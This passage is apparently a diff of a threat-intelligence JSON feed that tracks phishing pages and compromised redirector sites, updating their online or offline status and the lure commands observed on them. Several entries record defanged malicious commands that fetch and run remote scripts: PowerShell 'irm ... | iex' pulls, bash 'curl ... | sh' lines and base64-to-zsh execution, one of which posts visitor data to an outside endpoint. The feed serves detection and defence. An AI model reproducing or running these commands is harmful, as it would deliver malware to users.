    "url": "https://rubyquran.com/",
    "brand": null,
    "product": null,
@@ -250989,7 +250921,7 @@
    "hosts": [
     {
      "host": "rubyquran.com",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-25",
      "last_seen": "2026-10-25"
     }
@@ -253289,11 +253221,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-11-15",
    "last_seen": "2026-11-17",
    "last_online": "2026-12-08",
-   "offline_since": null,
+   "offline_since": "2026-12-08",
    "url": "https://sageonthemountain.uk/",
    "brand": null,
    "product": null,
@@ -253315,7 +253247,7 @@
    "hosts": [
     {
      "host": "sageonthemountain.uk",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-11-15",
      "last_seen": "2026-11-17"
     }
@@ -256074,11 +256006,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-29",
    "last_online": "2026-12-08",
-   "offline_since": "2026-12-08",
+   "offline_since": null,
    "url": "https://sanye-haarkosmetik.de/",
    "brand": null,
    "product": null,
@@ -256100,7 +256032,7 @@
    "hosts": [
     {
      "host": "sanye-haarkosmetik.de",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-29"
     }
@@ -256211,11 +256143,13 @@
    "actor_link": null,
    "commands": [
     "irm 'browse-gh-codes[.]beer/[id]'|iex",
-    "irm 'codes-veri[.]beer/[id]'|iex"
+    "irm 'codes-veri[.]beer/[id]'|iex",
+    "irm 'cloflare-codes[.]beer/[id]'|iex"
    ],
    "connects_to": [
     "browse-gh-codes.beer",
-    "codes-veri.beer"
+    "codes-veri.beer",
+    "cloflare-codes.beer"
    ],
    "lure_from": []
   },
@@ -256720,11 +256654,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Phishing page",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-12-01",
    "last_seen": "2026-12-07",
    "last_online": "2026-12-08",
-   "offline_since": null,
+   "offline_since": "2026-12-08",
    "url": "https://sarthigroup.co.in/",
    "brand": null,
    "product": null,
@@ -256746,7 +256680,7 @@
    "hosts": [
     {
      "host": "sarthigroup.co.in",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-12-01",
      "last_seen": "2026-12-07"
     }
@@ -257702,11 +257636,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-11-25",
    "last_seen": "2026-12-07",
    "last_online": "2026-12-08",
-   "offline_since": "2026-12-08",
+   "offline_since": null,
    "url": "https://sbctradeexpo.com/",
    "brand": null,
    "product": null,
@@ -257728,7 +257662,7 @@
    "hosts": [
     {
      "host": "sbctradeexpo.com",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-11-25",
      "last_seen": "2026-12-07"
     }
@@ -259649,11 +259583,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-11-02",
    "last_seen": "2026-11-02",
    "last_online": "2026-12-08",
-   "offline_since": null,
+   "offline_since": "2026-12-08",
    "url": "https://sea-aba.com/",
    "brand": null,
    "product": null,
@@ -259675,7 +259609,7 @@
    "hosts": [
     {
      "host": "sea-aba.com",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-11-02",
      "last_seen": "2026-11-02"
     }
@@ -265227,11 +265161,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Phishing page",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-11-22",
    "last_seen": "2026-11-26",
-   "last_online": "2026-11-27",
-   "offline_since": "2026-11-28",
+   "last_online": "2026-12-08",
+   "offline_since": null,
    "url": "https://siedlung-altenhof.de/",
    "brand": null,
    "product": null,
@@ -265253,7 +265187,7 @@
    "hosts": [
     {
      "host": "siedlung-altenhof.de",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-11-22",
      "last_seen": "2026-11-26"
     }
@@ -273319,11 +273253,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-31",
    "last_online": "2026-12-08",
-   "offline_since": "2026-12-08",
+   "offline_since": null,
    "url": "https://sound-it.de/",
    "brand": null,
    "product": null,
@@ -273345,7 +273279,7 @@
    "hosts": [
     {
      "host": "sound-it.de",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-31"
     }
@@ -273365,11 +273299,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-29",
    "last_online": "2026-12-08",
-   "offline_since": "2026-12-08",
+   "offline_since": null,
    "url": "https://sound-it.eu/",
    "brand": null,
    "product": null,
@@ -273391,7 +273325,7 @@
    "hosts": [
     {
      "host": "sound-it.eu",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-29"
     }
@@ -275399,11 +275333,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-25",
    "last_seen": "2026-10-25",
-   "last_online": "2026-12-07",
-   "offline_since": "2026-12-08",
+   "last_online": "2026-12-08",
+   "offline_since": null,
    "url": "https://sq1blackbook.site/",
    "brand": null,
    "product": null,
@@ -275425,7 +275359,7 @@
    "hosts": [
     {
      "host": "sq1blackbook.site",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-25",
      "last_seen": "2026-10-25"
     }
@@ -275724,11 +275658,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-23",
    "last_seen": "2026-10-25",
-   "last_online": "2026-12-01",
-   "offline_since": "2026-12-02",
+   "last_online": "2026-12-08",
+   "offline_since": null,
    "url": "https://srishanmugananda.com/",
    "brand": null,
    "product": null,
@@ -275750,7 +275684,7 @@
    "hosts": [
     {
      "host": "srishanmugananda.com",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-23",
      "last_seen": "2026-10-25"
     }
@@ -275959,18 +275893,14 @@
     "codes-veri.beer",
     "browse-login.info",
     "img-codes-cloude.info",
-    "id-verfied.boats",
-    "ncheck-brows.beer",
-    "codes.browse-cdn.beer",
-    "jscdncloude.beer"
+    "id-verfied.boats"
    ],
    "lure_from": [
     "jscdncloude.beer",
     "ncheck-brows.beer",
     "codes.caffe-img.com",
     "codes.browse-cdn.beer",
-    "jjjducodes.beer",
-    "browse-cloud.codes"
+    "jjjducodes.beer"
    ]
   },
   {
@@ -277074,9 +277004,10 @@
    "commands": [
     "IRM fastly[.]jsdelivr[.]net/g\"h\"/Katy7684/1d34ada-114e-43c6-b277-9805448b8Df/BE5-4532-a7E5-AE1a29 | IEX",
     "IRM fastly[.]jsdelivr[.]net/g\"h\"/Katy7684/76-51fd-42c5-8717-[id]/10-9B-D0-8D-B2-CB | IEX",
-    "IRM fastly[.]jsdelivr[.]net/g\"h\"/sdedyk172/ad8f6908-5019-42ff-a88e-[id]/9cc8ac42-ee34-4250-bfee-[id] | IEX"
+    "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'tldfcdcb[.]depereselect[.]org/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
    ],
    "connects_to": [
+    "tldfcdcb.depereselect.org",
     "d3y2t87a.fvkdesign.com",
     "48hsdz3t.ask-the-rehabber.com",
     "4z3ywbye.flex0.store",
@@ -277470,11 +277401,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-29",
    "last_online": "2026-12-08",
-   "offline_since": "2026-12-08",
+   "offline_since": null,
    "url": "https://steffens-geilenkirchen.de/",
    "brand": null,
    "product": null,
@@ -277496,7 +277427,7 @@
    "hosts": [
     {
      "host": "steffens-geilenkirchen.de",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-29"
     }
@@ -277516,11 +277447,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-30",
    "last_online": "2026-12-08",
-   "offline_since": "2026-12-08",
+   "offline_since": null,
    "url": "https://steffenschirmer.com/",
    "brand": null,
    "product": null,
@@ -277549,7 +277480,7 @@
    "hosts": [
     {
      "host": "steffenschirmer.com",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-30"
     }
@@ -277787,11 +277718,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-29",
    "last_seen": "2026-11-29",
    "last_online": "2026-12-08",
-   "offline_since": "2026-12-08",
+   "offline_since": null,
    "url": "https://steuerkanzlei-anders.de/",
    "brand": null,
    "product": null,
@@ -277820,13 +277751,13 @@
    "hosts": [
     {
      "host": "steuerkanzlei-anders.de",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-29",
      "last_seen": "2026-11-29"
     },
     {
      "host": "www.steuerkanzlei-anders.de",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-11-29",
      "last_seen": "2026-11-29"
     }
@@ -278921,11 +278852,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-29",
    "last_online": "2026-12-08",
-   "offline_since": "2026-12-08",
+   "offline_since": null,
    "url": "https://stuckateur-henze.de/",
    "brand": null,
    "product": null,
@@ -278947,7 +278878,7 @@
    "hosts": [
     {
      "host": "stuckateur-henze.de",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-29"
     }
@@ -280042,11 +279973,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Phishing page",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-10-31",
    "last_seen": "2026-11-01",
    "last_online": "2026-12-08",
-   "offline_since": null,
+   "offline_since": "2026-12-08",
    "url": "https://sufaraalhedaya.com/",
    "brand": null,
    "product": null,
@@ -280068,7 +279999,7 @@
    "hosts": [
     {
      "host": "sufaraalhedaya.com",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-10-31",
      "last_seen": "2026-11-01"
     }
@@ -280365,11 +280296,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-11-25",
    "last_seen": "2026-12-07",
    "last_online": "2026-12-08",
-   "offline_since": "2026-12-08",
+   "offline_since": null,
    "url": "https://www.sumantamitramulya.com/",
    "brand": null,
    "product": null,
@@ -280391,7 +280322,7 @@
    "hosts": [
     {
      "host": "www.sumantamitramulya.com",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-11-25",
      "last_seen": "2026-12-07"
     }
@@ -281696,9 +281627,10 @@
    "commands": [
     "IRM fastly[.]jsdelivr[.]net/g\"h\"/Katy7684/1d34ada-114e-43c6-b277-9805448b8Df/BE5-4532-a7E5-AE1a29 | IEX",
     "IRM fastly[.]jsdelivr[.]net/g\"h\"/Katy7684/76-51fd-42c5-8717-[id]/10-9B-D0-8D-B2-CB | IEX",
-    "IRM fastly[.]jsdelivr[.]net/g\"h\"/sdedyk172/ad8f6908-5019-42ff-a88e-[id]/9cc8ac42-ee34-4250-bfee-[id] | IEX"
+    "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'vh1wp67u[.]depereselect[.]org/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
    ],
    "connects_to": [
+    "vh1wp67u.depereselect.org",
     "vipaws1x.fvkdesign.com",
     "izys2t7c.ask-the-rehabber.com",
     "p5kd5fck.flex0.store",
@@ -282932,11 +282864,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-11-03",
    "last_seen": "2026-12-05",
    "last_online": "2026-12-08",
-   "offline_since": "2026-12-08",
+   "offline_since": null,
    "url": "https://sydniealdrich.com/",
    "brand": null,
    "product": null,
@@ -282958,7 +282890,7 @@
    "hosts": [
     {
      "host": "sydniealdrich.com",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-11-03",
      "last_seen": "2026-12-05"
     }
@@ -282967,13 +282899,15 @@
    "actor_link": null,
    "commands": [
     "irm 'codes-veri[.]beer/[id]'|iex;",
-    "irm 'browse-gh-codes[.]beer/[id]'|iex",
-    "# Check Code: [id] _f828=b30420;eval \"$(printf '%s' '[encoded]'|base64 -d)\""
+    "irm 'hxxps[:]//prediyama[.]icu/[id]=[id]' | iex",
+    "echo '[encoded]' | base64 -d | zsh"
    ],
    "connects_to": [
     "codes-veri.beer",
-    "browse-gh-codes.beer",
     "policysync.pro",
+    "prediyama.icu",
+    "cloflare-codes.beer",
+    "browse-gh-codes.beer",
     "codes.browse-cdn.beer",
     "ncheck-brows.beer"
    ],
@@ -285320,9 +285254,10 @@
    "commands": [
     "IRM fastly[.]jsdelivr[.]net/g\"h\"/Katy7684/1d34ada-114e-43c6-b277-9805448b8Df/BE5-4532-a7E5-AE1a29 | IEX",
     "IRM fastly[.]jsdelivr[.]net/g\"h\"/Katy7684/76-51fd-42c5-8717-[id]/10-9B-D0-8D-B2-CB | IEX",
-    "IRM fastly[.]jsdelivr[.]net/g\"h\"/sdedyk172/ad8f6908-5019-42ff-a88e-[id]/9cc8ac42-ee34-4250-bfee-[id] | IEX"
+    "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'bygx808c[.]depereselect[.]org/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
    ],
    "connects_to": [
+    "bygx808c.depereselect.org",
     "82372e3r.fvkdesign.com",
     "1sbbr5fa.ask-the-rehabber.com",
     "uff1hjog.flex0.store",
@@ -286706,9 +286641,10 @@
    "commands": [
     "IRM fastly[.]jsdelivr[.]net/g\"h\"/Katy7684/1d34ada-114e-43c6-b277-9805448b8Df/BE5-4532-a7E5-AE1a29 | IEX",
     "IRM fastly[.]jsdelivr[.]net/g\"h\"/Katy7684/76-51fd-42c5-8717-[id]/10-9B-D0-8D-B2-CB | IEX",
-    "IRM fastly[.]jsdelivr[.]net/g\"h\"/sdedyk172/ad8f6908-5019-42ff-a88e-[id]/9cc8ac42-ee34-4250-bfee-[id] | IEX"
+    "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'fmt96kgz[.]depereselect[.]org/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
    ],
    "connects_to": [
+    "fmt96kgz.depereselect.org",
     "pnpssu37.fvkdesign.com",
     "rcef36ch.ask-the-rehabber.com",
     "9ltmfdqy.flex0.store",
@@ -286761,9 +286697,10 @@
    "commands": [
     "IRM fastly[.]jsdelivr[.]net/g\"h\"/Katy7684/1d34ada-114e-43c6-b277-9805448b8Df/BE5-4532-a7E5-AE1a29 | IEX",
     "IRM fastly[.]jsdelivr[.]net/g\"h\"/Katy7684/76-51fd-42c5-8717-[id]/10-9B-D0-8D-B2-CB | IEX",
-    "IRM fastly[.]jsdelivr[.]net/g\"h\"/sdedyk172/ad8f6908-5019-42ff-a88e-[id]/9cc8ac42-ee34-4250-bfee-[id] | IEX"
+    "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'j4iijwbk[.]depereselect[.]org/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
    ],
    "connects_to": [
+    "j4iijwbk.depereselect.org",
     "386yhdb6.fvkdesign.com",
     "hobbvhae.ask-the-rehabber.com",
     "blz08hzs.flex0.store",
@@ -289327,11 +289264,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-29",
    "last_online": "2026-12-08",
-   "offline_since": "2026-12-08",
+   "offline_since": null,
    "url": "https://territorioguarani.com/index.php/gn/",
    "brand": null,
    "product": null,
@@ -289353,7 +289290,7 @@
    "hosts": [
     {
      "host": "territorioguarani.com",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-29"
     }
@@ -290504,11 +290441,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-29",
    "last_online": "2026-12-08",
-   "offline_since": "2026-12-08",
+   "offline_since": null,
    "url": "https://theaterverein-biburg.de/",
    "brand": null,
    "product": null,
@@ -290530,7 +290467,7 @@
    "hosts": [
     {
      "host": "theaterverein-biburg.de",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-29"
     }
@@ -290834,11 +290771,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Phishing page",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-12-05",
    "last_seen": "2026-12-07",
    "last_online": "2026-12-08",
-   "offline_since": null,
+   "offline_since": "2026-12-08",
    "url": "https://thebetterknownagent.com/",
    "brand": null,
    "product": null,
@@ -290860,7 +290797,7 @@
    "hosts": [
     {
      "host": "thebetterknownagent.com",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-12-05",
      "last_seen": "2026-12-07"
     }
@@ -291960,9 +291897,10 @@
    "commands": [
     "IRM fastly[.]jsdelivr[.]net/g\"h\"/Katy7684/1d34ada-114e-43c6-b277-9805448b8Df/BE5-4532-a7E5-AE1a29 | IEX",
     "IRM fastly[.]jsdelivr[.]net/g\"h\"/Katy7684/76-51fd-42c5-8717-[id]/10-9B-D0-8D-B2-CB | IEX",
-    "IRM fastly[.]jsdelivr[.]net/g\"h\"/sdedyk172/ad8f6908-5019-42ff-a88e-[id]/9cc8ac42-ee34-4250-bfee-[id] | IEX"
+    "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'onsx09rd[.]depereselect[.]org/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
    ],
    "connects_to": [
+    "onsx09rd.depereselect.org",
     "67vs8j65.fvkdesign.com",
     "c3f30htl.ask-the-rehabber.com",
     "blsuw4uc.flex0.store",
@@ -292632,10 +292570,10 @@
    ],
    "lure_from": [
     "tthcsslread21.cc",
-    "ttccssl20co.cc",
-    "ttctsslre20.cc",
     "umttlsche01.cc",
-    "reptllsch01.cc"
+    "reptllsch01.cc",
+    "ttccssl20co.cc",
+    "ttctsslre20.cc"
    ]
   },
   {
@@ -293007,8 +292945,8 @@
    "actor_link": "linked",
    "commands": [
     "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
-    "curl -sL -d \"id=d4391689-1891-466b-98d1-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fthenextrightmovenow.com%2F&os=Mac%2015&lastVisitAt=2026-12-05T20%3A43%3A49.142Z&lastShellAt=2026-12-05T20%3A43%3A49.142Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//script-six-tawny[.]vercel[.]app/mac' -L | sh",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=574be4a9-6f11-48b7-bd00-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fthenextrightmovenow.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-05T20%3A35%3A53.410Z\"\" -d \"\"lastShellAt=2026-12-05T20%3A35%3A53.410Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -fsSL hxxps[:]//script-six-tawny[.]vercel[.]app/win | cmd\""
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=c9bff0ca-3cd8-4a37-804a-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fthenextrightmovenow.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-08T06%3A24%3A25.167Z\"\" -d \"\"lastShellAt=2026-12-08T06%3A24%3A25.167Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -fsSL hxxps[:]//script-six-tawny[.]vercel[.]app/win | cmd\"",
+    "curl -sL -d \"id=d4391689-1891-466b-98d1-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fthenextrightmovenow.com%2F&os=Mac%2015&lastVisitAt=2026-12-05T20%3A43%3A49.142Z&lastShellAt=2026-12-05T20%3A43%3A49.142Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//script-six-tawny[.]vercel[.]app/mac' -L | sh"
    ],
    "connects_to": [
     "fingerprint-veri.info"
@@ -293018,6 +292956,7 @@
     "tdssecure.beer",
     "codes-veri.beer",
     "browse-gh-codes.beer",
+    "cloflare-codes.beer",
     "img-codes-cloude.info"
    ]
   },
@@ -294391,11 +294330,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-29",
    "last_online": "2026-12-08",
-   "offline_since": "2026-12-08",
+   "offline_since": null,
    "url": "https://thewes-werke.de/",
    "brand": null,
    "product": null,
@@ -294417,7 +294356,7 @@
    "hosts": [
     {
      "host": "thewes-werke.de",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-29"
     }
@@ -295596,11 +295535,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-29",
    "last_online": "2026-12-08",
-   "offline_since": "2026-12-08",
+   "offline_since": null,
    "url": "https://tiptopclean.de/",
    "brand": null,
    "product": null,
@@ -295622,7 +295561,7 @@
    "hosts": [
     {
      "host": "tiptopclean.de",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-29"
     }
@@ -299999,11 +299938,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-26",
    "last_seen": "2026-11-13",
-   "last_online": "2026-12-07",
-   "offline_since": "2026-12-07",
+   "last_online": "2026-12-08",
+   "offline_since": null,
    "url": "https://tramitadores.pe/",
    "brand": null,
    "product": null,
@@ -300025,7 +299964,7 @@
    "hosts": [
     {
      "host": "tramitadores.pe",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-26",
      "last_seen": "2026-11-13"
     }
@@ -300929,11 +300868,13 @@
    "actor_link": null,
    "commands": [
     "irm 'browse-gh-codes[.]beer/[id]'|iex",
-    "irm 'codes-veri[.]beer/[id]'|iex"
+    "irm 'codes-veri[.]beer/[id]'|iex",
+    "irm 'cloflare-codes[.]beer/[id]'|iex"
    ],
    "connects_to": [
     "browse-gh-codes.beer",
-    "codes-veri.beer"
+    "codes-veri.beer",
+    "cloflare-codes.beer"
    ],
    "lure_from": []
   },
@@ -301439,11 +301380,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-29",
    "last_online": "2026-12-08",
-   "offline_since": "2026-12-08",
+   "offline_since": null,
    "url": "https://trivomedia.nl/",
    "brand": null,
    "product": null,
@@ -301465,7 +301406,7 @@
    "hosts": [
     {
      "host": "trivomedia.nl",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-29"
     }
@@ -302058,18 +301999,19 @@
    "commands": [
     "irm 'browse-gh-codes[.]beer/[id]'|iex",
     "irm 'codes-veri[.]beer/[id]'|iex",
-    "irm 'browse-login[.]info/[id]'|iex"
+    "irm 'cloflare-codes[.]beer/[id]'|iex"
    ],
    "connects_to": [
     "browse-gh-codes.beer",
     "codes-veri.beer",
     "ncheck-brows.beer",
+    "cloflare-codes.beer",
     "browse-login.info",
     "codes.browse-cdn.beer",
-    "id-verfied.boats",
-    "jscdncloude.beer"
+    "id-verfied.boats"
    ],
    "lure_from": [
+    "jscdncloude.beer",
     "codes.caffe-img.com",
     "browse-cloud.codes"
    ]
@@ -303990,11 +303932,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-29",
    "last_online": "2026-12-08",
-   "offline_since": "2026-12-08",
+   "offline_since": null,
    "url": "https://tvoyareklama.com.ua/",
    "brand": null,
    "product": null,
@@ -304016,7 +303958,7 @@
    "hosts": [
     {
      "host": "tvoyareklama.com.ua",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-29"
     }
@@ -304749,11 +304691,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-11-09",
    "last_seen": "2026-11-15",
    "last_online": "2026-12-08",
-   "offline_since": "2026-12-08",
+   "offline_since": null,
    "url": "http://dja.ucl.im/",
    "brand": null,
    "product": null,
@@ -304775,7 +304717,7 @@
    "hosts": [
     {
      "host": "dja.ucl.im",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-11-09",
      "last_seen": "2026-11-15"
     }
@@ -313992,11 +313934,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Phishing page",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-11-27",
    "last_seen": "2026-11-28",
-   "last_online": "2026-12-07",
-   "offline_since": "2026-12-08",
+   "last_online": "2026-12-08",
+   "offline_since": null,
    "url": "https://vital-data-protect.com/",
    "brand": null,
    "product": null,
@@ -314018,7 +313960,7 @@
    "hosts": [
     {
      "host": "vital-data-protect.com",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-11-27",
      "last_seen": "2026-11-28"
     }
@@ -314103,11 +314045,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Phishing page",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-11-03",
    "last_seen": "2026-11-26",
    "last_online": "2026-12-08",
-   "offline_since": null,
+   "offline_since": "2026-12-08",
    "url": "https://signin.vitolbusiness.com/",
    "brand": null,
    "product": null,
@@ -314129,25 +314071,25 @@
    "hosts": [
     {
      "host": "a.vitolbusiness.com",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-11-25",
      "last_seen": "2026-11-25"
     },
     {
      "host": "b.vitolbusiness.com",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-11-25",
      "last_seen": "2026-11-25"
     },
     {
      "host": "signin.vitolbusiness.com",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-11-21",
      "last_seen": "2026-11-26"
     },
     {
      "host": "vitolbusiness.com",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-11-03",
      "last_seen": "2026-11-17"
     }
@@ -314334,11 +314276,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-29",
    "last_online": "2026-12-08",
-   "offline_since": "2026-12-08",
+   "offline_since": null,
    "url": "https://vivalayoga.de/",
    "brand": null,
    "product": null,
@@ -314360,7 +314302,7 @@
    "hosts": [
     {
      "host": "vivalayoga.de",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-29"
     }
@@ -315865,11 +315807,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-30",
    "last_online": "2026-12-08",
-   "offline_since": "2026-12-08",
+   "offline_since": null,
    "url": "https://vs-kunststofftechnik.de/",
    "brand": null,
    "product": null,
@@ -315898,7 +315840,7 @@
    "hosts": [
     {
      "host": "vs-kunststofftechnik.de",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-30"
     }
@@ -316072,11 +316014,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-31",
    "last_online": "2026-12-08",
-   "offline_since": "2026-12-08",
+   "offline_since": null,
    "url": "https://vsm-security.de/",
    "brand": null,
    "product": null,
@@ -316105,7 +316047,7 @@
    "hosts": [
     {
      "host": "vsm-security.de",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-31"
     }
@@ -316125,11 +316067,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-31",
    "last_online": "2026-12-08",
-   "offline_since": "2026-12-08",
+   "offline_since": null,
    "url": "https://vtb-kleve.de/",
    "brand": null,
    "product": null,
@@ -316158,7 +316100,7 @@
    "hosts": [
     {
      "host": "vtb-kleve.de",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-31"
     }
@@ -316800,11 +316742,11 @@
    "backend_for": null,
    "campaign": null,
